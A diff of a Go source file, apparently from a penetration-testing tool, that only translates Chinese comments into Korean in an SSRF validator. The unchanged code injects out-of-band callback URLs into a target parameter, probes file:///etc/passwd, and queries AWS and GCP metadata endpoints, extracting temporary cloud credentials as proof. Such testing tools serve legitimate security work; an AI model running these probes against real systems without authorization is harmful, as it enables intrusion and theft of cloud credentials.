@@ -8,38 +8,38 @@ import (
 	"time"
 )
 
-// SSRFOOB 是外带回连的接入面：工具层用 listener.Manager 实现它（起临时监听、
-// 按超时查会话 Preview 是否含 token），validators 包保持纯函数。
+// SSRFOOB은 대역 외 콜백의 접속 인터페이스입니다: 도구 계층은 listener.Manager로 이를 구현합니다(임시 리스너 시작,
+// 타임아웃으로 세션 Preview에 token 포함 여부를 조회), validators 패키지는 순수 함수로 유지한다.
 type SSRFOOB struct {
-	// Base 是回连 URL 前缀（不含 token），形如 http://<LHOST>:<LPORT>。
-	// 空 = 无法外带（未配置出口解析/监听不可用），OOB 探针跳过。
+	// Base는 콜백 URL 접두사(token 미포함)이며, 형식은 http://<LHOST>:<LPORT>이다.
+	// 비어 있음 = 외부 전송 불가(출구 해석 미설정/리스닝 사용 불가), OOB 프로브 건너뜀.
 	Base string
-	// Note 是外带通道不可用时的说明（透传进结果 Note）。
+	// Note는 대역 외 채널을 사용할 수 없을 때의 설명입니다(결과 Note로 그대로 전달됨).
 	Note string
-	// Wait 是 OOB 等待时长（<=0 用默认 8s）。
+	// Wait는 OOB 대기 시간입니다(<=0이면 기본 8s 사용).
 	Wait time.Duration
-	// WaitOOB 阻塞等待回连命中：返回 true 表示有连接携带 token。工具层查
-	// listener 会话 Preview 实现。
+	// WaitOOB 는 콜백 연결 적중을 블로킹 대기합니다: true 를 반환하면 token 을 가진 연결이 있음을 의미합니다. 도구 계층에서 조회
+	// listener 세션 Preview 구현.
 	WaitOOB func(token string, timeout time.Duration) bool
 }
 
-// RunSSRF 验证 SSRF 类，三组探针：
-//  1. OOB 型——参数注入回连 URL（http://cb/<token>），目标侧发起请求即命中
-//     （最可靠的执行级证据）；依赖外带通道可用。
-//  2. 文件读取响应型——file:///etc/passwd 等探针，断言响应含强特征；有响应
-//     回读即强信号。
-//  3. 云元数据型——169.254.169.254 等探针，断言响应含 ami-/instance-id 特征。
+// RunSSRF는 SSRF 유형을 검증하며, 세 그룹의 프로브:
+//  1. OOB 유형——파라미터 인젝션으로 콜백 URL(http://cb/<token>)을 주입하고, 대상 측이 요청을 보내면 바로 적중합니다
+//     (가장 신뢰할 수 있는 실행 수준 증거); 대역 외 채널이 사용 가능해야 합니다.
+//  2. 파일 읽기 응답형——file:///etc/passwd 등 프로브, 응답에 강한 특징이 포함됐다고 단언; 응답이 있으면
+//     다시 읽는 것 자체가 강한 신호다.
+//  3. 클라우드 메타데이터형——169.254.169.254 등의 프로브, 응답에 ami-/instance-id 특징이 포함된다고 단언합니다.
 //
-// verdict：OOB 命中 → pass；响应强特征命中 → pass（note 注明类型）；
-// 全未命中 → fail（不代表无 SSRF，只代表本组探针没打出来）。
+// verdict: OOB 적중 → pass; 응답의 강한 특징 적중 → pass(note에 유형 명시);
+// 전부 미탐지 → fail (SSRF 없음을 의미하지 않으며, 이 그룹 프로브가 찾아내지 못했을 뿐).
 func RunSSRF(ctx context.Context, client *http.Client, targetURL, param, token string, oob SSRFOOB) *Result {
 	var probes []ProbeResult
 
-	// 1) OOB 回连（最优先；命中即结束）
+	// 1) OOB 역연결(최우선; 적중 즉시 종료)
 	if oob.Base != "" && oob.WaitOOB != nil {
 		oobURL := oob.Base + "/" + token
 		for _, u := range probeURLs(targetURL, param, []string{oobURL}) {
-			_, _, _, _ = probeGet(ctx, client, u) // 触发注入（响应内容无所谓）
+			_, _, _, _ = probeGet(ctx, client, u) // 인젝션 트리거(응답 내용은 상관없음)
 		}
 		wait := oob.Wait
 		if wait <= 0 {
@@ -58,7 +58,7 @@ func RunSSRF(ctx context.Context, client *http.Client, targetURL, param, token s
 		}
 	}
 
-	// 2) 文件读取响应型（SSRF-with-response 最常见形态）
+	// 2) 파일 읽기 응답형 (SSRF-with-response의 가장 흔한 형태)
 	type respProbe struct {
 		name    string
 		value   string
@@ -85,7 +85,7 @@ func RunSSRF(ctx context.Context, client *http.Client, targetURL, param, token s
 		}
 	}
 
-	// 3) 云元数据型
+	// 3) 클라우드 메타데이터 유형
 	metaProbes := []respProbe{
 		{"meta_aws", "http://169.254.169.254/latest/meta-data/", []string{"ami-", "instance-id", "iam/security-credentials"}},
 		{"meta_gcp", "http://metadata.google.internal/computeMetadata/v1/", []string{"computeMetadata", "instance"}},
@@ -103,7 +103,7 @@ func RunSSRF(ctx context.Context, client *http.Client, targetURL, param, token s
 				),
 			})
 			if hit {
-				// 云元数据凭据深取（v0.4.93 能力域 #11）：提取临时凭据作为强证据。
+				// 클라우드 메타데이터 자격 증명 심층 추출(v0.4.93 능력 영역 #11): 임시 자격 증명을 강력한 증거로 추출합니다.
 				creds = ProbeCloudMeta(ctx, client, mp.value, mapName(mp.name))
 				if len(creds) > 0 {
 					r := joinProbes("ssrf", token, probes, "클라우드 메타데이터가 적중되었고 자격 증명이 추출되었습니다(credentials 필드 참조).")
@@ -121,7 +121,7 @@ func RunSSRF(ctx context.Context, client *http.Client, targetURL, param, token s
 	return joinProbes("ssrf", token, probes, note)
 }
 
-// mapName 把探针名映射到云厂商（凭据深取入口用）。
+// mapName은 프로브 이름을 클라우드 제공자에 매핑합니다(자격 증명 심층 조회 진입점용).
 func mapName(probeName string) string {
 	if strings.HasPrefix(probeName, "meta_gcp") {
 		return "gcp"
@@ -129,7 +129,7 @@ func mapName(probeName string) string {
 	return "aws"
 }
 
-// containsAny 判断响应是否含任一强特征。
+// containsAny는 응답에 강한 특징이 하나라도 포함되는지 판단합니다.
 func containsAny(body string, signals []string) bool {
 	for _, s := range signals {
 		if s != "" && stringsContains(body, s) {
@@ -139,7 +139,7 @@ func containsAny(body string, signals []string) bool {
 	return false
 }
 
-// firstHit 返回首个命中的特征串（给结论文案用）。
+// firstHit는 첫 번째로 일치한 시그니처 문자열을 반환합니다(결론 문구용).
 func firstHit(body string, signals []string) string {
 	for _, s := range signals {
 		if s != "" && stringsContains(body, s) {
